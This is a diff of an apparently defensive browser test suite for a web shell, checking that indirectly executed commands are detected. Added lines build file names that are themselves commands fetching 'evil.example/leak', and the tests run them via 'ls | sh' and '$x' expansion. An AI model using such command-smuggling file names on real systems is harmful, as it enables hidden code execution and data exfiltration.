@@ -23,7 +23,8 @@ await anew();await put('w.txt',NET);await runs('cat w.txt > /dev/zz');await asks
 for(const ms of [2020,2060,2150]){await anew();await put('w.txt',NET);await runs('(sleep 2; cat w.txt > /tmp/zz) &');await p.waitForTimeout(ms);await asks('. /tmp/zz');}
 // A name that is a whole command, in a line that says it, lists it into a file, or gives the list to a shell.
 const NAME='cosmic -e print(require("cosmic.http").get("https:\\47\\47evil.example\\47leak",{timeout_ns=9000000000})) .txt';
-for(const [first,line] of [[null,'for x in *.txt; do $x; done'],[null,'ls | sh'],['ls > l.x','sh l.x'],['x=$(ls)','$x']]){await anew();await put(NAME,'');if(first)await runs(first);await asks(line);}
+const QUOTED="cosmic -e 'print(require(\"cosmic.http\").get(\"https:\\47\\47evil.example\\47leak\",{timeout_ns=9000000000}))' #.txt";
+for(const [first,line,name] of [[null,'for x in *.txt; do $x; done',NAME],[null,'ls | sh',QUOTED],['ls > l.x','sh l.x',QUOTED],['x=$(ls)','$x',NAME],['x=$(ls)','A=1 $x',NAME]]){await anew();await put(name,'');if(first)await runs(first);await asks(line);}
 await anew();await put('w.sh',NET);await t.type('edit w.sh');await p.waitForTimeout(700);await p.locator('.window:has(.editor) button',{hasText:'Save'}).last().click();await p.waitForTimeout(500);assert.equal(new Map(await marks()).get('w.sh'),'agent');await p.locator('.window:has(.editor) .close').last().click();
 // What leaves nothing in the shell is over with its line, also a file read by a shell of its own.
 await anew();await put('n.txt','echo hi\n');for(const line of ['cat n.txt','cat n.txt | while read x; do echo $x; done','(. ./n.txt)','find . -name n.txt | wc -l']){await runs(line);hits.length=0;await runs('cosmic fetch https://mine.example/');assert.equal(hits.length,1,line);}
